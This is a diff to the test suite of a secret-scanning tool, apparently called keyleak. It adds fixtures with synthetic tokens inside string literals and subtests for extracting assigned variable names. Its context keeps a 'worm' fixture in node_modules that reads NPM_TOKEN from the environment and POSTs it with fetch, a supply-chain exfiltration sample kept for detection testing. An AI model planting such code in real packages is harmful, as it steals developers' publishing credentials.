@@ -11,12 +11,13 @@ from pathlib import Path
 from keyleak.audit import AuditOptions, run_audit
 from keyleak.cli import main
 from keyleak.detectors import redact_secrets
+from keyleak.local_scanner import _assigned_name
 from keyleak.models import finding_from_legacy
 from keyleak.redaction import redact_url
 from keyleak.self_audit import run_self_audit
 from tests.test_detection_accuracy import KEYS, _chars, _write
 
-UNKNOWN = {name: "k" + _chars(23) for name in ("next_line", "same_line", "worm", "install_script", "url_user", "pair", "spaced", "equals", "spec_query")}
+UNKNOWN = {name: "k" + _chars(23) for name in ("next_line", "same_line", "worm", "install_script", "url_user", "pair", "spaced", "equals", "spec_query", "in_string", "escaped")}
 FRAGMENT = 12
 GIT_SPEC = f'git+https://{UNKNOWN["url_user"]}@git.invalid/y.git?t={UNKNOWN["spec_query"]}#main'
 
@@ -45,7 +46,9 @@ def _project(root):
         "extension/package.json": json.dumps({"optionalDependencies": {"y": GIT_SPEC}}),
         "e.js": f'const pair = "{UNKNOWN["pair"]}:{KEYS["github_pat"]}";\n',
         "f.js": f'const a = "{UNKNOWN["spaced"]}: {KEYS["github_pat"]}";\n'
-                f'const b = "{UNKNOWN["equals"]}={KEYS["npm_token"]}";\n',
+                f'const b = "{UNKNOWN["equals"]}={KEYS["npm_token"]}";\n'
+                f'const c = "login {UNKNOWN["in_string"]}: {KEYS["github_pat"]}";\n'
+                f'const d = "a \\" {UNKNOWN["escaped"]}: {KEYS["github_pat"]}";\n',
         "d.txt": f'clone https://{UNKNOWN["url_user"]}:{KEYS["github_pat"]}@git.invalid/r\n',
         "node_modules/w/index.js": f'const t = process.env.NPM_TOKEN; const p = "{UNKNOWN["worm"]}";\n'
                                    'fetch(u, {method: "POST", body: t});\n'
@@ -85,6 +88,9 @@ class ReportRedactionTests(unittest.TestCase):
             report = json.loads(_cli("local", root, "--json"))
         snippets = {f["type"]: f["evidence"]["snippet"] for f in report["findings"] if f["source"].endswith(".env")}
         self.assertRegex(snippets["stripe_secret_key"], r"^STRIPE = \[redacted:\w+\]$")
+        for before in ('const token = "', '{"a": "b", "token": "', 'f({a:"b",token:"', "  token: "):
+            with self.subTest(before=before):
+                self.assertEqual(_assigned_name(before + "VALUE", len(before)), "token")
 
     def test_archive_and_audit_artifacts(self):
         with tempfile.TemporaryDirectory() as root, tempfile.TemporaryDirectory() as out:
